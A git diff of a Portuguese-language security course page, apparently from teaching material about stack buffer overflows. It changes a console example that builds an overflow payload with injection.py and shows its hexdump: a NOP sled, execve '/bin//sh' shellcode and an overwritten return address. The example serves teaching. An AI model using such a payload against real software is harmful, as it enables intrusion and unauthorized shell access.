@@ -625,7 +625,7 @@ Utilizando o programa utilitário `injection.py` presente no repositório
 [class-security](https://github.com/jpzm/class-security/).
 
 ```console
-term@sec$ ./injection.py 42 50ddffffff7f `objdump -d shell-dc | ./extract.awk` | xxd
+term@sec$ ./injection.py 42 50ddffffff7f `objdump -d shell | ./extract.awk` | xxd
 00000000: 9090 4831 c050 682f 2f62 69c7 4424 046e  ..H1.Ph//bi.D$.n
 00000010: 2f73 68b0 3b48 89e7 4831 f648 31d2 0f05  /sh.;H..H1.H1...
 00000020: b03c 4831 ff0f 0590 9090 50dd ffff ff7f  .<H1......P.....
